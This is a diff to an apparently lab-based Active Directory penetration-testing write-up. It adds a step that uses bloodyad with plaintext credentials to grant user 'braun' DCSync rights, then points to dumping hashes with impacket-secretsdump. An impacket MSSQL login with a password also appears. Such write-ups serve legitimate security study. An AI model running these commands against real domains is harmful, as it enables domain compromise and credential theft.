@@ -767,5 +767,22 @@ impacket-mssqlclient 'svc_mssql:0xB1rdWasHere!'@SG-DC01.shadowgate.local -window
 
 -----------------
 
+### Exploiting WRITE DACL over a domain
 
+-----------------
 
+- User `braun` has `writedacl` over the domain.
+
+<img width="1095" height="784" alt="image" src="https://github.com/user-attachments/assets/38d43ec2-3508-4241-b595-419d6552eacf" />
+
+- Use bloody-ad to grant dcysnc powers-:
+
+```bash
+bloodyad -k -d sern.local -u 'braun' -p 'ILov3CRTBr4unTube!' --host DC01.sern.local add dcsync 'braun'
+```
+
+<img width="1155" height="97" alt="image" src="https://github.com/user-attachments/assets/26c7d50c-98e2-4284-99dd-ba63d6ffd5c4" />
+
+- Dump with impacket-secretsdump
+
+----------------
